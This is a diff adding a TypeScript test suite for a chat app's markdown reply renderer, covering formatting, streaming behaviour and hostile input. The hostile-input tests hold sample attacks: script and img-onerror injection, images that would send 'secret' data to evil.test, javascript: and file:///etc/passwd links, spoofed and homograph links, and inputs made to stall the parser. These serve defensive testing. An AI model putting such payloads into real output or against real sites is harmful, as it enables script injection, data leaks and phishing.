@@ -1,0 +1,270 @@
+// @vitest-environment happy-dom
+// Replies as formatted text: what it draws, what hostile text can't make it
+// do, and that nothing already shown changes while a reply streams in.
+import { act, createElement } from "react";
+import { createRoot } from "react-dom/client";
+import type { Root } from "react-dom/client";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { Message, ReplyText } from "../index.ts";
+
+(globalThis as { IS_REACT_ACT_ENVIRONMENT?: boolean }).IS_REACT_ACT_ENVIRONMENT = true;
+let root: Root;
+let host: HTMLElement;
+beforeEach(() => {
+  host = document.body.appendChild(document.createElement("div"));
+  root = createRoot(host);
+});
+afterEach(async () => {
+  await act(async () => root.unmount());
+  host.remove();
+});
+const show = async (text: string, streaming = false) => {
+  await act(async () => root.render(createElement(ReplyText, { text, streaming })));
+  return host.querySelector<HTMLElement>(".nova-reply")!;
+};
+const tags = (el: Element) => [...el.children].map((c) => c.tagName.toLowerCase());
+
+describe("formatting", () => {
+  it("paragraphs, headings, lists, quotes, rules, code and tables", async () => {
+    const el = await show("# Big\n\nA *b* **c** `d` line\nand the next\n\n- one\n  1. in\n- two\n\n3. three\n\n> quoted\n> *more*\n\n---\n\n```ts\nlet x = 1;\n\nlet y;\n```\n\n| a | b |\n|:-:|--:|\n| 1 | |\n| `x \\| y` | **2** |\n");
+    expect(tags(el)).toEqual(["h3", "p", "ul", "ol", "blockquote", "hr", "figure", "div"]);
+    expect(el.querySelector("h3")!.textContent).toBe("Big");
+    expect(el.querySelector("p")!.innerHTML).toBe("A <em>b</em> <strong>c</strong> <code>d</code> line\nand the next");
+    expect(el.querySelector("ul > li > ol > li")!.textContent).toBe("in");
+    expect(el.querySelector(":scope > ol")!.getAttribute("start")).toBe("3");
+    expect(el.querySelector("blockquote")!.textContent).toBe("quoted\nmore");
+    expect(el.querySelector("pre")!.textContent).toBe("let x = 1;\n\nlet y;");
+    expect([...el.querySelectorAll("tr")].map((r) => [...r.children].map((c) => c.textContent))).toEqual([["a", "b"], ["1", ""], ["x | y", "2"]]);
+    expect([...el.querySelectorAll("th")].map((c) => c.dataset["align"])).toEqual(["center", "end"]);
+  });
+
+  it("code in a list or quote keeps its own indentation only; long code keeps every line", async () => {
+    const el = await show("- a\n  ```js\n  f(\n    x\n  )\n  ```\n\n> ```\n> q\n> ```");
+    expect([...el.querySelectorAll("pre")].map((p) => p.textContent)).toEqual(["f(\n  x\n)", "q"]);
+    const long = Array.from({ length: 205 }, (_, i) => (i % 40 === 39 ? "" : `line ${i}`)).join("\n");
+    expect((await show("```\n" + long + "\n```")).querySelector("pre")!.textContent).toBe(long);
+  });
+
+  it("Copy copies the code as it is, and says when it could not", async () => {
+    const wrote: string[] = [];
+    vi.stubGlobal("navigator", { ...navigator, clipboard: { writeText: async (t: string) => void wrote.push(t) } });
+    const el = await show("```sh\necho 1\necho 2\n```");
+    const b = el.querySelector<HTMLButtonElement>("figcaption button")!;
+    await act(async () => b.click());
+    expect(wrote).toEqual(["echo 1\necho 2"]);
+    expect(b.textContent).toBe("Copied");
+    vi.stubGlobal("navigator", {});
+    document.execCommand = () => false;
+    await act(async () => b.click());
+    expect(b.textContent).toBe("Couldn't copy");
+    expect(document.querySelector("textarea")).toBeNull();
+    vi.unstubAllGlobals();
+  });
+
+  it("anything else shows as written", async () => {
+    for (const t of ["~~gone~~", "a[0] and b[1]", "[x][y]", "2 * 3 * 4", "snake_case_name", "[ ] to do", "Title\n===", "$x^2$", "a & b &unknown; c", "[ref]: http://x.y"]) {
+      expect((await show(t)).textContent!.replace(" (x.y)", ""), t).toBe(t);
+    }
+    expect((await show("a &amp; b &#169; &lt;i&gt; \\*c\\*")).textContent).toBe("a & b © <i> *c*");
+  });
+});
+
+describe("hostile text", () => {
+  it("no HTML, no image, nothing that loads by itself", async () => {
+    const el = await show(
+      [
+        "<img src=https://evil.test/?q=secret onerror=alert(1)> <script>alert(1)</script>",
+        "<iframe src=https://evil.test></iframe>\n<style>@import 'https://evil.test'</style>\n<link rel=preload href=https://evil.test>",
+        "![secret](https://evil.test/p.png?d=secret) ![](https://evil.test/q.png) ![x](data:image/png;base64,AA) ![r][evil]\n\n[evil]: https://evil.test/r.png",
+        "[![badge](https://evil.test/b.svg)](https://evil.test/click)",
+        "&lt;img src=x&gt; `<img src=x>`\n\n```html\n<img src=https://evil.test>\n```",
+      ].join("\n\n"),
+    );
+    expect(el.querySelectorAll("img, script, iframe, style, link, object, embed, svg, video, audio, source, form, input, base, meta")).toHaveLength(0);
+    for (const n of el.querySelectorAll("*")) for (const a of n.attributes) expect(["class", "href", "target", "rel", "referrerpolicy", "title", "type", "aria-label", "tabindex", "role", "data-level"], `${n.tagName} ${a.name}`).toContain(a.name.toLowerCase());
+    expect(el.textContent).toContain("<script>alert(1)</script>");
+    const image = [...el.querySelectorAll("a")].find((a) => a.textContent === "Image: secret")!;
+    expect([image.getAttribute("href"), image.nextElementSibling!.textContent]).toEqual(["https://evil.test/p.png?d=secret", " (evil.test)"]);
+  });
+
+  it("a long line of dashes, dots or stars is no nesting: the rest stays formatted", async () => {
+    for (const line of ["-".repeat(60), "*".repeat(60), "+".repeat(60), ".".repeat(60), `+${"-".repeat(60)}+`]) {
+      expect((await show(`a **b**\n\n${line}\n\nc`)).querySelectorAll("strong"), line).toHaveLength(1);
+    }
+    const deep = await show(`a **b**\n\n${"> ".repeat(30)}c`);
+    expect([deep.querySelectorAll("strong").length, deep.textContent!.startsWith("a **b**")]).toEqual([0, true]);
+  });
+
+  it("links: only http(s), never with a name or password in them", async () => {
+    for (const url of ["javascript:alert(1)", "JaVaScRiPt:alert(1)", "java&#115;cript:alert(1)", "data:text/html,x", "vbscript:x", "file:///etc/passwd", "//evil.test", "/api/sessions", "#sessions", "mailto:a@b.c", "https://bank.com@evil.test/", "http://u:p@evil.test", "https://", "\u0001javascript:alert(1)"]) {
+      const el = await show(`[click](<${url}>) and ${url}`);
+      expect(el.querySelectorAll("a"), url).toHaveLength(0);
+      expect(el.textContent, url).toContain("click");
+    }
+  });
+
+  it("links: a new tab that learns nothing; the site is said whenever the words don't", async () => {
+    const one = async (t: string) => {
+      const el = await show(t);
+      const a = el.querySelector("a")!;
+      expect([a.target, a.rel, a.getAttribute("referrerpolicy")]).toEqual(["_blank", "noopener noreferrer", "no-referrer"]);
+      expect(a.title).toBe(a.getAttribute("href"));
+      return el.textContent;
+    };
+    expect(await one("See https://docs.test/a_b_(c). Ok")).toBe("See https://docs.test/a_b_(c). Ok");
+    expect(await one("[https://docs.test/](https://docs.test/)")).toBe("https://docs.test/");
+    expect(await one("[docs.test](https://docs.test)")).toBe("docs.test");
+    expect(await one("[docs](https://docs.test/x)")).toBe("docs (docs.test)");
+    expect(await one("[https://bank.com](https://evil.test)")).toBe("https://bank.com (evil.test)");
+    // A Cyrillic "а": it reads as bank.com, and is not.
+    expect(await one("https://bаnk.com")).toBe("https://bаnk.com (xn--bnk-6cd.com)");
+    expect(await one("[**docs**](https://docs.test)")).toBe("docs (docs.test)");
+    expect(await one("[bank.com‮](https://evil.test)")).toContain("(evil.test)");
+  });
+
+  const big = 100_000;
+  const slow: Record<string, string> = {
+    quotes: ">".repeat(big), "spaced quotes": "> ".repeat(big / 2) + "a", lists: "- ".repeat(big / 2) + "a", numbers: "1. ".repeat(big / 3) + "a",
+    "indented lists": Array.from({ length: 300 }, (_, i) => `${"  ".repeat(i)}- a`).join("\n"),
+    stars: "*".repeat(big / 2) + "a" + "*".repeat(big / 2), openers: "*a ".repeat(big / 3), closers: "a* ".repeat(big / 3), mixed: "*a _b **c ".repeat(big / 10),
+    brackets: "[".repeat(big), "bracket pairs": "[".repeat(big / 2) + "]".repeat(big / 2), "half links": "[a](".repeat(big / 4), images: "![".repeat(big / 2),
+    ticks: Array.from({ length: 440 }, (_, i) => "`".repeat(i)).join(" "), urls: "http://a.b/".repeat(big / 11), "url end": `http://a.b/${".".repeat(big)}`, parens: `http://a.b/${")".repeat(big)}`,
+    bars: "|a".repeat(big / 2), table: `|a|b|\n|-|-|\n${"|x|y|\n".repeat(big / 6)}`, "wide delimiter": `|a\n${"|-".repeat(big / 2)} x`, spaces: `a${" ".repeat(big)}b`, lines: "\n ".repeat(big / 2),
+    entities: "&".repeat(big), escapes: "\\".repeat(big), hosts: "http".repeat(big / 4),
+  };
+  for (const [name, text] of Object.entries(slow)) {
+    it(`text made to be slow or to overflow: ${name}`, async () => {
+      for (const streaming of [true, false]) {
+        const t = performance.now();
+        const el = await show(text, streaming);
+        // Far above what it takes (tens of ms; a table of 16,000 rows, seconds in this DOM); far below what quadratic work on this much would.
+        expect(performance.now() - t).toBeLessThan(10_000);
+        expect(el).not.toBeNull();
+      }
+    }, 30_000);
+  }
+});
+
+const DOC = `# Moving the backups
+
+Start with **what is there** now, *then* move it. Use \`restic\` for this; see [the manual](https://restic.readthedocs.io/en/stable/) or https://example.com/a?b=c.
+
+1. Stop the hub: \`npm run hub:stop\`
+2. Copy **every *file* here** over
+   - not the [cache](https://x.test/a_(b)), and
+   - _not_ the logs
+3. Start it
+
+| Machine | Disk | Free |
+|:--|--:|---|
+| Beelink | 512 GB | **200 GB** |
+| Dell | 2 TB | a \\| b |
+
+\`\`\`sh
+# comment **not bold**
+for f in *.md; do
+  echo "\`$f\`"
+done
+\`\`\`
+
+> A quote with ***both*** and a
+> second line.
+
+---
+
+Math: a[0] + b[1], 3 < 4 && 5 > 4, f(x) &amp; more!
+
+\`\`\`
+open at the end | not a table`;
+
+describe("while it streams", () => {
+  it("what is shown stays: at every character, the start of what the whole reply says", async () => {
+    const whole = (await show(DOC)).textContent!;
+    await act(async () => root.render(null));
+    const firsts = new Map<string, Element>();
+    let longest = 0;
+    for (let i = 1; i <= DOC.length; i++) {
+      const el = await show(DOC.slice(0, i), true);
+      const now = el.textContent!.trimEnd();
+      expect(whole.startsWith(now) || `${now} @ ${JSON.stringify(DOC.slice(Math.max(0, i - 30), i))}`, `at ${i}`).toBe(true);
+      // It keeps up: what waits is never more than a link or a table's line.
+      expect(now.length, `at ${i}`).toBeGreaterThanOrEqual(longest);
+      longest = now.length;
+      for (const [k, c] of [...el.children].entries()) {
+        const id = `${k} ${c.tagName}`;
+        expect(firsts.get(id) ?? c, id).toBe(c);
+        firsts.set(id, c);
+        expect(c.tagName).toBe([...firsts.entries()].find(([x]) => x.startsWith(`${k} `))![1].tagName);
+      }
+    }
+    const kept = [...host.querySelectorAll(".nova-reply > *")];
+    await show(DOC);
+    expect([...host.querySelectorAll(".nova-reply > *")]).toEqual(kept);
+    expect(host.querySelector(".nova-reply")!.textContent).toBe(whole);
+  });
+
+  it("half of anything never flashes raw", async () => {
+    for (const [half, shown] of [
+      ["Read [the man", "Read"], ["Read [the manual](https://exam", "Read"], ["Look ![pic](http", "Look"], ["It is **very imp", "It is very imp"], ["It is **", "It is"], ["Run `npm r", "Run npm r"],
+      ["Run `npm run`", "Run npm run"], ["Text\n\n| a | b", "Text"], ["Text\n\n| a | b |\n|--", "Text"], ["Text\n\n``", "Text"], ["Text\n\n```py", "Text"], ["Text\n\n-", "Text"], ["Text\n--", "Text"], ["Text\n\n#", "Text"],
+      ["```\na\n``", "CodeCopya"], ["a *b", "a b"], ["x &am", "x"],
+    ] as const) {
+      await act(async () => root.render(null));
+      expect((await show(half, true)).textContent!.trim(), half).toBe(shown);
+    }
+  });
+
+  it("a selection in the text being written stays", async () => {
+    const el = await show("Some words being wri", true);
+    const text = el.querySelector("p")!.querySelector("span")!.firstChild as Text;
+    await show("Some words being written, and more", true);
+    expect(el.querySelector("p")!.querySelector("span")!.firstChild).toBe(text);
+    expect(text.data).toBe("Some words being written, and more");
+    await show("Some words being written, and more.\n\nNext", true);
+    await show("Some words being written, and more.\n\nNext.");
+    expect(text.isConnected).toBe(true);
+  });
+
+  it("one very long list is not drawn again for every word, and is whole at the end", async () => {
+    const line = "- one thing\n";
+    const text = line.repeat(2000);
+    let drawn = 0;
+    let seen = 0;
+    for (let i = 12_000; i <= text.length; i += 12) {
+      const n = (await show(text.slice(0, i), true)).querySelectorAll("li").length;
+      if (n !== seen) drawn++;
+      seen = n;
+    }
+    expect(drawn).toBeLessThan(25);
+    expect((await show(text)).querySelectorAll("li")).toHaveLength(2000);
+  });
+
+  it("a long reply costs the same at its end as at its start", async () => {
+    const block = `${DOC}\n\`\`\`\n\n`;
+    const long = block.repeat(Math.ceil(100_000 / block.length));
+    await show(long.slice(0, 50), true);
+    const time = async (from: number) => {
+      const t = performance.now();
+      for (let i = 0; i < 40; i++) await show(long.slice(0, from + i * 30), true);
+      return performance.now() - t;
+    };
+    const early = await time(2000);
+    for (let i = 4000; i < 95_000; i += 2000) await show(long.slice(0, i), true);
+    const late = await time(95_000);
+    expect(late).toBeLessThan(Math.max(1500, early * 12));
+  });
+});
+
+describe("a reply's Message", () => {
+  it("is not read out piece by piece, and is said once when it is whole", async () => {
+    const draw = (text: string, busy: boolean, note?: string) =>
+      act(async () => root.render(createElement(Message, { from: "nova", time: "09:41", busy, ...(note ? { note } : {}), children: createElement(ReplyText, { text, streaming: busy }) })));
+    await draw("Hel", true);
+    const status = host.querySelector("[role=status]")!;
+    expect([status.textContent, host.querySelector("article")!.getAttribute("aria-live"), host.querySelector("article")!.getAttribute("aria-busy")]).toEqual(["", "off", "true"]);
+    await draw("Hello\n\n```\nx\n```", false, "Stopped");
+    expect(host.querySelector("[role=status]")).toBe(status);
+    expect(status.textContent).toBe("HelloCodex Stopped");
+    expect(host.querySelector("article")!.hasAttribute("aria-busy")).toBe(false);
+  });
+});
